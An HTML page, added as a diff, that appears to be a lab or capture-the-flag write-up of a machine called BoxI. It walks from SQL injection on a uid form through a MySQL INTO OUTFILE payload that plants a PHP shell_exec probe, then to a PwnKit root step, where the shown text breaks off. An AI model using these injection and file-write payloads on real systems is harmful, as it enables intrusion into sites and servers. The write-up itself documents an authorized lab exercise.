@@ -1,0 +1,1215 @@
+<!doctype html>
+<html lang="en" id="top">
+
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width,initial-scale=1">
+    <meta name="color-scheme" content="dark">
+    <title>BoxI · Web form to verified root</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link rel="preconnect" href="https://cdn.jsdelivr.net" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fontsource/monaspace-neon@5.3.1/400.min.css">
+    <style>
+        :root {
+            color-scheme: dark;
+            --bg: #06080e;
+            --fg: #f3f1ec;
+            --text: #d1d2d6;
+            --sub: #a9adb5;
+            --gold: #d8c9a3;
+            --line: #25282f;
+            --tech: "Monaspace Neon", monospace;
+            --top: 66px;
+            --gap: clamp(40px, 6vw, 88px)
+        }
+
+        * {
+            box-sizing: border-box
+        }
+
+        html {
+            scroll-padding-top: calc(var(--top) + 20px);
+            scrollbar-width: thin;
+            scrollbar-color: #454851 var(--bg)
+        }
+
+        body {
+            margin: 0;
+            background: var(--bg);
+            color: var(--text);
+            font: 16px/1.72 "Roboto Mono", monospace;
+            letter-spacing: -.019em
+        }
+
+        a,
+        button {
+            font: inherit;
+            color: inherit;
+            text-decoration: none
+        }
+
+        a:hover,
+        button:hover {
+            color: var(--gold)
+        }
+
+        button {
+            border: 0;
+            background: none;
+            cursor: pointer
+        }
+
+        button:disabled {
+            opacity: .35;
+            cursor: default
+        }
+
+        a:focus-visible,
+        button:focus-visible {
+            outline: 2px solid var(--gold);
+            outline-offset: 3px
+        }
+
+        ::selection {
+            background: #806326;
+            color: #f3f1ec
+        }
+
+        .plate text::selection {
+            fill: #f3f1ec;
+            background: #806326
+        }
+
+        [hidden],
+        html:not(.ready) .buttons,
+        html[data-motion=off] .replay {
+            display: none !important
+        }
+
+        main,
+        .bar,
+        footer {
+            width: min(1280px, 90%);
+            margin-inline: auto
+        }
+
+        header {
+            position: sticky;
+            top: 0;
+            z-index: 3;
+            background: var(--bg);
+            border-bottom: 1px solid var(--line)
+        }
+
+        .bar,
+        nav,
+        .facts,
+        .chapter-title,
+        .captionhead,
+        footer,
+        .buttons,
+        .motion {
+            display: flex;
+            align-items: center;
+            gap: 18px
+        }
+
+        .bar {
+            height: var(--top);
+            font-size: 14px
+        }
+
+        .brand {
+            font-weight: 500;
+            color: var(--fg)
+        }
+
+        nav {
+            color: var(--sub)
+        }
+
+        .motion {
+            margin-left: auto;
+            border: 1px solid var(--line);
+            padding: 6px 12px;
+            gap: 8px;
+            font: 12px/1.5 var(--tech)
+        }
+
+        .motion span,
+        .num,
+        .captionhead b {
+            color: var(--gold);
+            font-weight: 400
+        }
+
+        .skip {
+            position: fixed;
+            top: -120px;
+            left: 12px;
+            z-index: 8
+        }
+
+        .skip:focus {
+            top: 8px;
+            background: var(--bg);
+            padding: 8px
+        }
+
+        h1,
+        h2,
+        p,
+        figure {
+            margin: 0
+        }
+
+        h1,
+        h2 {
+            font-weight: 350;
+            line-height: 1.26;
+            letter-spacing: -.04em;
+            color: var(--fg);
+            text-wrap: balance
+        }
+
+        h1 {
+            font-size: clamp(40px, 5vw, 68px)
+        }
+
+        h2 {
+            font-size: clamp(21px, 2vw, 29px)
+        }
+
+        p {
+            max-width: 72ch;
+            text-wrap: pretty
+        }
+
+        .lede {
+            padding-top: clamp(38px, 5vw, 70px)
+        }
+
+        .lede>p {
+            margin: 18px 0 30px;
+            font-size: clamp(16px, 1.3vw, 19px)
+        }
+
+        .facts,
+        figcaption,
+        button,
+        footer,
+        code,
+        .num {
+            font: 13px/1.65 var(--tech);
+            letter-spacing: 0
+        }
+
+        .facts {
+            border-top: 1px solid var(--line);
+            padding-top: 16px;
+            flex-wrap: wrap
+        }
+
+        .facts span:last-child {
+            margin-left: auto
+        }
+
+        .story {
+            margin-top: clamp(38px, 4vw, 58px)
+        }
+
+        .intro {
+            padding-bottom: 44px
+        }
+
+        .intro h2,
+        .result h2 {
+            font-size: 15px;
+            font-weight: 500;
+            letter-spacing: 0;
+            margin-bottom: 12px
+        }
+
+        .intro p {
+            padding: 18px 22px;
+            border: 1px solid var(--line);
+            font-size: 14px
+        }
+
+        .stage {
+            padding: 28px 0 54px;
+            border-top: 1px solid var(--line);
+            scroll-margin-top: 12px
+        }
+
+        .chapter-title {
+            align-items: baseline;
+            margin-bottom: 16px
+        }
+
+        .num {
+            min-width: 24px
+        }
+
+        .stage>p {
+            padding-left: 44px
+        }
+
+        .evidence {
+            margin: 16px 0 0 44px;
+            border-top: 1px solid var(--line);
+            padding-top: 10px
+        }
+
+        .evidence h3 {
+            margin: 0 0 5px;
+            color: var(--sub);
+            font: 11px/1.5 var(--tech);
+            letter-spacing: .08em;
+            text-transform: uppercase
+        }
+
+        .evrow {
+            display: grid;
+            grid-template-columns: minmax(112px, .24fr) minmax(0, 1fr);
+            gap: 12px;
+            padding: 7px 0;
+            border-top: 1px solid #25282f7a;
+            align-items: start;
+            font-size: 13px;
+            line-height: 1.58
+        }
+
+        .evrow>b {
+            font: 12px/1.6 var(--tech);
+            color: var(--sub);
+            font-weight: 400
+        }
+
+        .evrow pre {
+            margin: 0;
+            white-space: pre-wrap;
+            overflow-wrap: anywhere;
+            font: 12px/1.65 var(--tech);
+            color: var(--text)
+        }
+
+        .evrow code,
+        .evrow span {
+            font: 12px/1.65 var(--tech);
+            color: var(--text);
+            overflow-wrap: anywhere
+        }
+
+        .result {
+            padding: 42px 0;
+            display: grid;
+            grid-template-columns: 1fr .82fr;
+            gap: var(--gap);
+            border-top: 1px solid var(--line);
+            font-size: 15px
+        }
+
+        footer {
+            justify-content: space-between;
+            padding: 20px 0;
+            border-top: 1px solid var(--line);
+            color: var(--sub)
+        }
+
+        figure {
+            max-width: 540px;
+            margin: 0 auto 18px;
+            width: 100%
+        }
+
+        .plate {
+            display: block;
+            width: 100%;
+            height: auto;
+            fill: none;
+            stroke: #777b85;
+            stroke-width: 1.15;
+            font: 15px var(--tech);
+            letter-spacing: 0
+        }
+
+        .plate text {
+            stroke: none;
+            fill: var(--text)
+        }
+
+        .plate .label {
+            font-size: 17px
+        }
+
+        .plate .micro {
+            font-size: 13px
+        }
+
+        .plate .tiny {
+            font-size: 12px
+        }
+
+        .plate .accent {
+            fill: var(--gold)
+        }
+
+        .plate .shape {
+            fill: #11141b;
+            stroke: #858991
+        }
+
+        .plate .hit {
+            fill: #d8c9a31b;
+            stroke: var(--gold)
+        }
+
+        .plate .wire,
+        .plate .mark {
+            stroke: var(--gold);
+            stroke-width: 1.5
+        }
+
+        .plate .dash {
+            stroke-dasharray: 4 5
+        }
+
+        .plate .dot {
+            fill: var(--gold);
+            stroke: none
+        }
+
+        .captionhead {
+            justify-content: space-between;
+            gap: 8px;
+            min-height: 44px;
+            letter-spacing: .12em
+        }
+
+        .buttons {
+            gap: 1px
+        }
+
+        .buttons button {
+            width: 44px;
+            height: 44px;
+            display: grid;
+            place-items: center
+        }
+
+        .buttons svg {
+            width: 18px;
+            height: 18px;
+            fill: none;
+            stroke: currentColor;
+            stroke-width: 1.5;
+            stroke-linecap: round;
+            stroke-linejoin: round
+        }
+
+        figcaption {
+            margin-top: 10px;
+            color: var(--sub);
+            font: 12px/1.6 var(--tech)
+        }
+
+        @media(min-width:901px) and (max-width:1179px) {
+            figure {
+                max-width: clamp(400px, calc(981.897px - 49.101vw), 540px)
+            }
+        }
+
+        @media(min-width:1180px) {
+            .wide .stage {
+                display: grid;
+                grid-template-columns: minmax(0, 1.18fr) minmax(280px, .82fr);
+                column-gap: var(--gap);
+                align-items: start;
+                padding-bottom: 58px
+            }
+
+            .wide .stage>.chapter-title {
+                grid-column: 1;
+                grid-row: 1
+            }
+
+            .wide .stage>figure {
+                grid-column: 2;
+                grid-row: 1/span 2;
+                max-width: none;
+                margin: 0
+            }
+
+            .wide .stage>p {
+                grid-column: 1;
+                grid-row: 2
+            }
+
+            .wide .stage>.evidence {
+                grid-column: 1;
+                grid-row: 3;
+                margin-top: 20px
+            }
+
+            .wide .plate {
+                max-height: calc(100vh - var(--top) - 100px)
+            }
+        }
+
+        @media(max-width:900px) {
+            :root {
+                --top: 58px
+            }
+
+            main,
+            footer {
+                max-width: 660px
+            }
+
+            .stage>p,
+            .evidence {
+                padding-left: 0;
+                margin-left: 0
+            }
+
+            .chapter-title,
+            .bar,
+            .facts {
+                gap: 12px
+            }
+
+            .evrow {
+                grid-template-columns: 1fr;
+                gap: 3px
+            }
+
+            .result {
+                grid-template-columns: 1fr;
+                gap: 22px
+            }
+
+            .plate .micro {
+                font-size: 14px
+            }
+
+            .plate .tiny {
+                font-size: 13px
+            }
+
+            .intro p {
+                padding: 16px
+            }
+
+            body {
+                font-size: 15px
+            }
+        }
+
+        @media(max-width:640px) {
+            nav {
+                display: none
+            }
+
+            .facts span:last-child {
+                width: 100%
+            }
+
+            .bar {
+                gap: 8px
+            }
+
+            .motion {
+                font-size: 11px
+            }
+
+            .num {
+                min-width: 18px
+            }
+
+            footer {
+                font-size: 11px
+            }
+        }
+
+        @media(max-width:480px) {
+            .plate text {
+                font-size: 17px
+            }
+
+            .plate .label {
+                font-size: 19px
+            }
+
+            .plate .micro {
+                font-size: 15px
+            }
+
+            .plate .tiny {
+                font-size: 14px
+            }
+
+            .evrow pre,
+            .evrow code,
+            .evrow span {
+                font-size: 11px
+            }
+        }
+
+        @media(prefers-reduced-motion:no-preference) {
+
+            html[data-motion=on] .stage:not(.seen)>.chapter-title,
+            html[data-motion=on] .stage:not(.seen)>figure,
+            html[data-motion=on] .stage:not(.seen)>p,
+            html[data-motion=on] .stage:not(.seen)>.evidence {
+                opacity: 0;
+                visibility: hidden
+            }
+
+            html[data-motion=on] .stage.play-in>.chapter-title {
+                animation: arrive .48s cubic-bezier(.16, 1, .3, 1) both
+            }
+
+            html[data-motion=on] .stage.play-in>figure {
+                animation: arrive .58s cubic-bezier(.16, 1, .3, 1) .04s both
+            }
+
+            html[data-motion=on] .stage.play-in>p,
+            html[data-motion=on] .stage.play-in>.evidence {
+                animation: arrive .5s cubic-bezier(.16, 1, .3, 1) .1s both
+            }
+
+            html[data-motion=on] .play .draw {
+                animation: draw .7s cubic-bezier(.19, 1, .22, 1) var(--t, 0s) backwards
+            }
+
+            html[data-motion=on] .play .reveal {
+                animation: reveal .62s cubic-bezier(.22, 1, .36, 1) var(--t, 0s) backwards
+            }
+
+            html[data-motion=on] .play .rise {
+                animation: rise .55s cubic-bezier(.16, 1, .3, 1) var(--t, 0s) backwards
+            }
+        }
+
+        @keyframes arrive {
+            from {
+                opacity: 0;
+                transform: translateY(10px);
+                filter: blur(1px)
+            }
+
+            to {
+                opacity: 1;
+                transform: translateY(0);
+                filter: blur(0)
+            }
+        }
+
+        @keyframes draw {
+            from {
+                stroke-dasharray: 1;
+                stroke-dashoffset: 1
+            }
+
+            to {
+                stroke-dasharray: 1;
+                stroke-dashoffset: 0
+            }
+        }
+
+        @keyframes reveal {
+            from {
+                clip-path: inset(0 100% 0 0)
+            }
+
+            to {
+                clip-path: inset(0)
+            }
+        }
+
+        @keyframes rise {
+            from {
+                opacity: 0;
+                transform: translateY(12px)
+            }
+
+            to {
+                opacity: 1;
+                transform: translateY(0)
+            }
+        }
+
+        @media print {
+
+            header,
+            footer,
+            .buttons,
+            .motion {
+                display: none !important
+            }
+
+            .wide .stage {
+                display: block;
+                padding-bottom: 18px
+            }
+
+            .stage {
+                break-inside: avoid;
+                min-height: 0
+            }
+
+            * {
+                animation: none !important;
+                print-color-adjust: exact
+            }
+        }
+
+        .flag-copy {
+            display: grid;
+            gap: 7px;
+            min-width: 0
+        }
+
+        .flag-copy>p {
+            margin: 0;
+            font: 12px/1.6 var(--tech);
+            overflow-wrap: anywhere
+        }
+
+        .flag-copy>span {
+            font: 12px/1.65 var(--tech);
+            color: var(--text)
+        }
+
+        .flag-reveal {
+            min-width: 0
+        }
+
+        .flag-reveal summary {
+            display: grid;
+            width: 100%;
+            grid-template-areas: "swap";
+            justify-items: center;
+            align-items: center;
+            min-height: 44px;
+            padding: 8px 12px;
+            overflow: hidden;
+            border: 1px solid var(--line);
+            background: #0b0d12;
+            cursor: pointer;
+            list-style: none;
+            color: var(--gold);
+            font: 12px/1.6 var(--tech);
+            text-decoration: underline;
+            text-underline-offset: 3px
+        }
+
+        .flag-reveal summary::-webkit-details-marker {
+            display: none
+        }
+
+        .flag-reveal summary:focus-visible {
+            outline: 2px solid var(--gold);
+            outline-offset: 3px
+        }
+
+        .flag-reveal summary>* {
+            grid-area: swap
+        }
+
+        .flag-reveal summary[aria-disabled="true"] {
+            cursor: wait
+        }
+
+        .flag-prompt {
+            display: block;
+            opacity: 1;
+            clip-path: inset(0);
+            transition: opacity .22s ease, clip-path .38s cubic-bezier(.16, 1, .3, 1)
+        }
+
+        .flag-secret {
+            display: block;
+            visibility: hidden;
+            font: 12px/1.6 var(--tech);
+            overflow-wrap: anywhere;
+            color: var(--fg);
+            text-decoration: none;
+            opacity: .25;
+            clip-path: inset(0 100% 0 0);
+            filter: blur(2px)
+        }
+
+        .flag-reveal[open] .flag-prompt {
+            opacity: 0;
+            clip-path: inset(0 0 0 100%)
+        }
+
+        .flag-reveal[open] .flag-secret {
+            visibility: visible;
+            opacity: 1;
+            clip-path: inset(0);
+            filter: none
+        }
+
+        @media(prefers-reduced-motion:reduce) {
+            .flag-prompt {
+                transition: none !important
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <a class="skip" href="#walkthrough">Skip to the walkthrough</a>
+    <header>
+        <div class="bar"><a class="brand" href="#top">BoxI</a>
+            <nav aria-label="Page sections"><a href="#top">Challenge</a><a href="#walkthrough">Walkthrough</a><a
+                    href="#findings">Findings</a></nav><button class="motion" type="button" aria-pressed="true"
+                aria-label="Scene motion" hidden>Motion <span>On</span></button>
+        </div>
+    </header>
+    <main>
+        <div class="lede">
+            <h1>BoxI</h1>
+            <p>A public <code>uid</code> form exposed SQL injection. MySQL could write into the served uploads folder,
+                and a temporary PHP probe ran as <code>www-data</code>. A tested PwnKit path then reached root.</p>
+            <div class="facts"><strong>WEB CHALLENGE</strong><span>uid form → MySQL FILE → www-data</span><span>PwnKit
+                    test → uid 0</span><span><i>08</i> scenes</span></div>
+        </div>
+        <div class="story">
+            <section class="intro">
+                <h2>The challenge</h2>
+                <p>Authorized BoxI local-lab assessment. The route began at the HTTP portal, confirmed command
+                    execution, tested one privilege-escalation path, verified the intended flags, and removed temporary
+                    probes. The separate writable account-file finding was not used to reach root.</p>
+            </section>
+            <div id="walkthrough">
+                <section class="stage" id="surface" aria-labelledby="surface-title">
+                    <div class="chapter-title"><span class="num">01</span>
+                        <h2 id="surface-title"><a href="#surface">What did the web surface expose?</a></h2>
+                    </div>
+                    <figure id="plate-surface"><svg class="plate" role="img" aria-labelledby="surface-t surface-d"
+                            viewBox="0 0 480 384">
+                            <title id="surface-t">HTTP entry and paths disclosed by robots.txt</title>
+                            <desc id="surface-d">A full TCP scan found HTTP on port 80. The portal exposed a uid form.
+                                robots.txt disclosed two paths, but not database or host details.</desc><text
+                                class="label accent" x="32" y="44">OBSERVED WEB ENTRY</text><text class="micro" x="32"
+                                y="74">FULL TCP CONNECT SCAN · PORTS 1–65535</text>
+                            <path class="shape" d="M32 88H448" />
+                            <rect class="shape" x="48" y="108" width="116" height="76" /><text class="micro" x="106"
+                                y="138" text-anchor="middle">TCP / 80</text><text class="label accent" x="106" y="164"
+                                text-anchor="middle">HTTP</text>
+                            <path class="wire draw" d="M164 146H220" pathLength="1" />
+                            <rect class="hit reveal" x="220" y="108" width="204" height="76" style="--t:.18s" /><text
+                                class="micro" x="240" y="138">WEB PORTAL</text><text class="label accent" x="240"
+                                y="164">uid form</text><text class="micro" x="48" y="236">robots.txt DISCLOSED</text>
+                            <rect class="shape" x="48" y="248" width="384" height="34" /><text class="tiny" x="64"
+                                y="270">/m3diNf66/</text>
+                            <rect class="shape" x="48" y="290" width="384" height="34" /><text class="tiny" x="64"
+                                y="312">/se3reTdir540/uploads/</text><text class="tiny" x="32" y="356">PATHS ARE LEADS ·
+                                DB/HOST DETAILS NOT VISIBLE YET</text>
+                        </svg>
+                        <figcaption>
+                            <div class="captionhead"><span>SCENE <b>01</b></span></div>A disclosed path is a lead, not
+                            proof of compromise.
+                        </figcaption>
+                    </figure>
+                    <p>A full TCP connect scan found Apache serving HTTP on port 80. Every other TCP port in the scanned
+                        range was closed or filtered; UDP was not assessed. <code>/robots.txt</code> disclosed
+                        <code>/m3diNf66/</code> and <code>/se3reTdir540/uploads/</code>. The user lookup form at
+                        <code>/se3reTdir540/</code> accepted a <code>uid</code> value. The page title was “Web Portal”.
+                        jQuery 1.7.2 was confirmed from its file header; exploitability was not assessed.
+                    </p>
+                    <div class="evidence">
+                        <h3>Observed entry points</h3>
+                        <div class="evrow"><b>Disclosed paths</b>
+                            <pre><code>/m3diNf66/
+/se3reTdir540/uploads/
+Form: uid at /se3reTdir540/</code></pre>
+                        </div>
+                        <div class="evrow"><b>Scan boundary</b><span>TCP ports 1–65535 scanned. UDP not assessed. No
+                                other TCP service was reported open.</span></div>
+                    </div>
+                </section>
+                <section class="stage" id="sqli" aria-labelledby="sqli-title">
+                    <div class="chapter-title"><span class="num">02</span>
+                        <h2 id="sqli-title"><a href="#sqli">Did the uid input alter the database query?</a></h2>
+                    </div>
+                    <figure id="plate-sqli"><svg class="plate" role="img" aria-labelledby="sqli-t sqli-d"
+                            viewBox="0 0 480 384">
+                            <title id="sqli-t">Controlled uid input and returned rows</title>
+                            <desc id="sqli-d">A quote-only value caused a MySQL syntax error. A controlled tautology
+                                returned three rows, confirming query manipulation.</desc><text class="label accent"
+                                x="32" y="44">CONTROLLED INPUT PAIR</text><text class="micro" x="32" y="74">SAME uid
+                                FORM · ONE INPUT CHANGE</text>
+                            <rect class="shape" x="32" y="92" width="416" height="92" /><text class="micro" x="48"
+                                y="120">QUOTE-ONLY</text><text class="micro" x="48" y="148">MySQL syntax
+                                error</text><text class="tiny" x="48" y="170">SIGNAL ONLY · NOT PROOF BY ITSELF</text>
+                            <rect class="hit reveal" x="32" y="204" width="416" height="112" style="--t:.2s" /><text
+                                class="micro accent" x="48" y="232">TRUE CONDITION</text><text class="micro" x="48"
+                                y="262">uid=1' OR '1'='1' -- -</text><text class="label accent" x="48" y="294">3 ROWS ·
+                                IDs 1, 2, 3</text>
+                        </svg>
+                        <figcaption>
+                            <div class="captionhead"><span>SCENE <b>02</b></span></div>The error was a signal; the
+                            controlled row change confirmed injection.
+                        </figcaption>
+                    </figure>
+                    <p>A quote-only <code>uid</code> value produced a MySQL syntax error. A controlled tautology
+                        returned three rows (IDs 1, 2, and 3) through the same form, confirming SQL injection.</p>
+                    <div class="evidence">
+                        <h3>Retained test</h3>
+                        <div class="evrow"><b>Boolean input</b>
+                            <pre><code>uid=1' OR '1'='1' -- -</code></pre>
+                        </div>
+                        <div class="evrow"><b>Observed result</b><span>Three rows returned: IDs 1, 2, and 3.</span>
+                        </div>
+                    </div>
+                </section>
+                <section class="stage" id="schema" aria-labelledby="schema-title">
+                    <div class="chapter-title"><span class="num">03</span>
+                        <h2 id="schema-title"><a href="#schema">What did controlled UNION queries identify?</a></h2>
+                    </div>
+                    <figure id="plate-schema"><svg class="plate" role="img" aria-labelledby="schema-t schema-d"
+                            viewBox="0 0 480 384">
+                            <title id="schema-t">Enumerated database structure</title>
+                            <desc id="schema-d">Controlled UNION queries identified the aiweb1 database, two tables, and
+                                their columns.</desc><text class="label accent" x="32" y="44">ENUMERATED
+                                STRUCTURE</text><text class="micro" x="32" y="74">MySQL 5.7.27 · DATABASE aiweb1</text>
+                            <path class="shape" d="M32 88H448" /><text class="tiny" x="48" y="112">TABLE</text><text
+                                class="tiny" x="192" y="112">OBSERVED COLUMNS</text>
+                            <rect class="shape" x="32" y="124" width="416" height="48" /><text class="micro" x="48"
+                                y="154">systemUser</text><text class="tiny" x="192" y="154">id · userName ·
+                                password</text>
+                            <rect class="shape" x="32" y="180" width="416" height="48" /><text class="micro" x="48"
+                                y="210">user</text><text class="tiny" x="192" y="210">id · firstName ·
+                                lastName</text><text class="micro" x="32" y="260">DB PRINCIPAL</text><text class="tiny"
+                                x="192" y="260">aiweb1user@localhost</text><text class="micro accent" x="32"
+                                y="292">USERNAMES</text><text class="tiny" x="192" y="292">t00r · aiweb1pwn ·
+                                u3er</text><text class="tiny" x="32" y="328">USER ROWS · firstName /
+                                lastName</text><text class="tiny" x="32" y="352">admin/admin · root/root ·
+                                mysql/mysql</text>
+                        </svg>
+                        <figcaption>
+                            <div class="captionhead"><span>SCENE <b>03</b></span></div>Controlled queries returned the
+                            schema and observed records.
+                        </figcaption>
+                    </figure>
+                    <p>Controlled <code>UNION SELECT</code> queries identified database <code>aiweb1</code>, MySQL
+                        <code>5.7.27-0ubuntu0.18.04.1</code>, and tables <code>systemUser(id,userName,password)</code>
+                        and <code>user(id,firstName,lastName)</code>. The extracted database principal was
+                        <code>aiweb1user@localhost</code>; the <code>systemUser</code> rows included usernames
+                        <code>t00r</code>, <code>aiweb1pwn</code>, and <code>u3er</code>. The <code>user</code> rows
+                        displayed <code>admin/admin</code>, <code>root/root</code>, and <code>mysql/mysql</code> as
+                        first-name/last-name pairs.
+                    </p>
+                    <div class="evidence">
+                        <h3>Observed schema and records</h3>
+                        <div class="evrow"><b>Database</b><code>aiweb1</code></div>
+                        <div class="evrow"><b>Tables</b><code>systemUser</code> and <code>user</code></div>
+                        <div class="evrow"><b>Database principal</b><code>aiweb1user@localhost</code></div>
+                        <div class="evrow"><b>Usernames</b><code>t00r</code>, <code>aiweb1pwn</code>, <code>u3er</code>
+                        </div>
+                        <div class="evrow"><b>user rows</b><code>admin/admin</code>, <code>root/root</code>,
+                            <code>mysql/mysql</code>
+                        </div>
+                    </div>
+                </section>
+                <section class="stage" id="outfile" aria-labelledby="outfile-title">
+                    <div class="chapter-title"><span class="num">04</span>
+                        <h2 id="outfile-title"><a href="#outfile">Could MySQL write into the served uploads folder?</a>
+                        </h2>
+                    </div>
+                    <figure id="plate-outfile"><svg class="plate" role="img" aria-labelledby="outfile-t outfile-d"
+                            viewBox="0 0 480 384">
+                            <title id="outfile-t">MySQL FILE write boundary and temporary probe</title>
+                            <desc id="outfile-d">The database account had FILE privilege, restricted by secure_file_priv
+                                to the served uploads folder. INTO OUTFILE wrote a temporary PHP probe; the form
+                                response did not verify the file.</desc><text class="label accent" x="32" y="44">MySQL
+                                FILE → SERVED DIRECTORY</text>
+                            <rect class="shape" x="32" y="88" width="164" height="82" /><text class="micro" x="48"
+                                y="118">MySQL</text><text class="tiny" x="48" y="146">FILE privilege</text>
+                            <path class="wire draw" d="M196 128H284" pathLength="1" />
+                            <rect class="hit reveal" x="284" y="88" width="164" height="82" style="--t:.2s" /><text
+                                class="micro" x="300" y="118">UPLOADS PATH</text><text class="tiny" x="300"
+                                y="146">secure_file_priv</text><text class="tiny" x="300" y="164">allowed
+                                location</text>
+                            <rect class="shape" x="32" y="190" width="416" height="64" /><text class="micro" x="48"
+                                y="218">INTO OUTFILE → TEMPORARY PHP PROBE</text><text class="tiny" x="48" y="242">PHP
+                                body: shell_exec("id")</text>
+                            <rect class="hit reveal" x="32" y="268" width="416" height="62" style="--t:.28s" /><text
+                                class="micro accent" x="48" y="294">FORM RESPONSE: “No Result”</text><text class="tiny"
+                                x="48" y="318">Independent HTTP check still required</text><text class="tiny" x="32"
+                                y="356">WRITE ≠ EXECUTION · VERIFY SEPARATELY</text>
+                        </svg>
+                        <figcaption>
+                            <div class="captionhead"><span>SCENE <b>04</b></span></div>The form said “No Result”; a
+                            separate request had to verify the write.
+                        </figcaption>
+                    </figure>
+                    <p>The database account had MySQL <code>FILE</code> privilege. <code>secure_file_priv</code>
+                        constrained file operations to the web-served uploads directory. A direct
+                        <code>UNION SELECT ... INTO OUTFILE</code> request wrote a temporary PHP file containing only an
+                        <code>id</code> probe. This was a database file write, not a conventional browser upload. An
+                        earlier <code>sqlmap --sql-query</code> attempt failed because that route required stacked-query
+                        support; the direct form input worked.
+                    </p>
+                    <div class="evidence">
+                        <h3>Retained write evidence</h3>
+                        <div class="evrow"><b>Allowed target path</b>
+                            <pre><code>/home/www/html/web1x27b1468fcca093db/se3reTdir540/uploads/</code></pre>
+                        </div>
+                        <div class="evrow"><b>Injected uid value</b>
+                            <pre><code>uid=1' UNION SELECT 0x3c3f706870206563686f207368656c6c5f657865632822696422293b203f3e,'','' INTO OUTFILE '/home/www/html/web1x27b1468fcca093db/se3reTdir540/uploads/usertmp_1eaa3b317a8f4fe093bc2772319d6cde.php' FIELDS TERMINATED BY '' LINES TERMINATED BY '' #</code></pre>
+                        </div>
+                        <div class="evrow"><b>Decoded PHP body</b>
+                            <pre><code>&lt;?php echo shell_exec("id"); ?&gt;</code></pre>
+                        </div>
+                        <div class="evrow"><b>Response boundary</b><span>The form returned <code>No Result</code>. That
+                                response alone did not establish file creation or execution.</span></div>
+                    </div>
+                </section>
+                <section class="stage" id="execute" aria-labelledby="execute-title">
+                    <div class="chapter-title"><span class="num">05</span>
+                        <h2 id="execute-title"><a href="#execute">Did the written PHP execute as the web account?</a>
+                        </h2>
+                    </div>
+                    <figure id="plate-execute"><svg class="plate" role="img" aria-labelledby="execute-t execute-d"
+                            viewBox="0 0 480 384">
+                            <title id="execute-t">Separate HTTP request and observed process identity</title>
+                            <desc id="execute-d">An independent HTTP GET to the temporary PHP file returned uid 33 and
+                                the www-data group. The probe was removed later; its URL then returned 404.</desc><text
+                                class="label accent" x="32" y="44">INDEPENDENT EXECUTION CHECK</text>
+                            <rect class="shape" x="32" y="100" width="112" height="80" /><text class="micro" x="88"
+                                y="132" text-anchor="middle">OUTFILE</text><text class="tiny" x="88" y="156"
+                                text-anchor="middle">temporary PHP</text>
+                            <path class="wire draw" d="M144 140H184" pathLength="1" />
+                            <rect class="hit reveal" x="184" y="100" width="112" height="80" style="--t:.18s" /><text
+                                class="micro" x="240" y="132" text-anchor="middle">HTTP GET</text><text class="tiny"
+                                x="240" y="152" text-anchor="middle">separate</text><text class="tiny" x="240" y="168"
+                                text-anchor="middle">request</text>
+                            <path class="wire draw" d="M296 140H336" pathLength="1" style="--t:.26s" />
+                            <rect class="shape" x="336" y="100" width="112" height="80" /><text class="micro" x="392"
+                                y="132" text-anchor="middle">RESPONSE</text><text class="tiny accent" x="392" y="156"
+                                text-anchor="middle">uid=33</text><text class="micro accent" x="32"
+                                y="224">www-data</text><text class="tiny" x="160" y="224">gid=33 · groups=33</text>
+                            <path class="dash" d="M32 252H448" /><text class="micro" x="48" y="284">CLEANUP</text><text
+                                class="tiny" x="48" y="308">Probe removed</text><text class="tiny" x="48" y="332">Later
+                                URL check: HTTP 404</text>
+                        </svg>
+                        <figcaption>
+                            <div class="captionhead"><span>SCENE <b>05</b></span></div>The separate GET returned uid 33,
+                            confirming execution as www-data.
+                        </figcaption>
+                    </figure>
+                    <p>A GET to the exact temporary file returned
+                        <code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code>. This confirmed code
+                        execution under the web-server account. The probe was later removed and its URL returned HTTP
+                        404. The database write response and the execution result are separate observations.
+                    </p>
+                    <div class="evidence">
+                        <h3>Independent verification</h3>
+                        <div class="evrow"><b>Request path</b>
+                            <pre><code>GET /se3reTdir540/uploads/usertmp_1eaa3b317a8f4fe093bc2772319d6cde.php</code></pre>
+                        </div>
+                        <div class="evrow"><b>Observed output</b>
+                            <pre><code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+                        </div>
+                        <div class="evrow"><b>Cleanup check</b><span>The temporary probe was removed; a later URL check
+                                returned HTTP 404.</span></div>
+                    </div>
+                </section>
+                <section class="stage" id="pwnkit" aria-labelledby="pwnkit-title">
+                    <div class="chapter-title"><span class="num">06</span>
+                        <h2 id="pwnkit-title"><a href="#pwnkit">Which tested privilege path reached root?</a></h2>
+                    </div>
+                    <figure id="plate-pwnkit"><svg class="plate" role="img" aria-labelledby="pwnkit-t pwnkit-d"
+                            viewBox="0 0 480 304">
+                            <title id="pwnkit-t">Observed PwnKit identity transition</title>
+                            <desc id="pwnkit-d">The test changed the process identity from www-data uid 33 to uid 0
+                                root. Host evidence included the Polkit version and root-owned SUID pkexec binary.
+                            </desc><text class="label accent" x="32" y="44">IDENTITY TEST · PwnKit</text><text
+                                class="micro" x="32" y="72">BEFORE → TEST → OBSERVED RESULT</text>
+                            <rect class="shape" x="32" y="100" width="104" height="80" /><text class="micro" x="84"
+                                y="128" text-anchor="middle">START</text><text class="tiny" x="84" y="148"
+                                text-anchor="middle">www-data</text><text class="tiny accent" x="84" y="166"
+                                text-anchor="middle">uid=33</text>
+                            <path class="wire draw" d="M136 140H164" pathLength="1" />
+                            <rect class="hit reveal" x="164" y="100" width="152" height="80" style="--t:.18s" /><text
+                                class="micro" x="240" y="128" text-anchor="middle">TESTED</text><text class="tiny"
+                                x="240" y="148" text-anchor="middle">PwnKit</text><text class="tiny" x="240" y="166"
+                                text-anchor="middle">CVE-2021-4034</text>
+                            <path class="wire draw" d="M316 140H344" pathLength="1" style="--t:.26s" />
+                            <rect class="hit reveal" x="344" y="100" width="104" height="80" style="--t:.32s" /><text
+                                class="micro" x="396" y="128" text-anchor="middle">RESULT</text><text
+                                class="tiny accent" x="396" y="152" text-anchor="middle">uid=0(root)</text>
+                            <path class="dash" d="M32 200H448" /><text class="micro" x="32" y="228">HOST
+                                EVIDENCE</text><text class="tiny" x="32" y="250">Polkit
